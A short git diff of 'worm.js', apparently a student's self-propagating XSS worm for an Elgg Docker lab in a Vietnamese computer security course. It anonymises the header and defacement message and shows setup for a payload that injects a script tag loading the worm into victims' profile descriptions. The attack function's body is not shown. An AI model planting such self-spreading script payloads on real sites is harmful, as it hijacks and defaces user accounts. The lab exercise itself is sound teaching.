@@ -1,6 +1,5 @@
 /*
  * worm.js — Self-Propagation XSS Worm (Link approach)
- * Đề tài: 06. XSS — Nhóm 6, An toàn máy tính (CompSec K68A4)
  *
  * CÁCH HOẠT ĐỘNG (chỉ trong môi trường lab Docker Elgg):
  *  1. Payload trong Brief Description của nạn nhân có thẻ:
@@ -27,12 +26,11 @@
 
   // ==== THÔNG SỐ NHÓM 6 ====
   var ATTACKER_GUID = 59;        // GUID của samy (xác minh bằng profile URL)
-  var MSV = "23001913";          // Mã sinh viên của thành viên thực hiện
   var WORM_URL = "http://localhost:8000/worm.js";
 
   // Payload <= 250 ký tự đặt trong Brief Description của nạn nhân
   var PAYLOAD = '<script src="' + WORM_URL + '"></script>';
-  var HACK_MSG = "Tài khoản này đã bị Hack bởi " + MSV;
+  var HACK_MSG = "Tài khoản bị hack";
 
   // ==== PHẦN TẤN CÔNG — chạy khi elgg đã sẵn sàng ====
   function attack() {
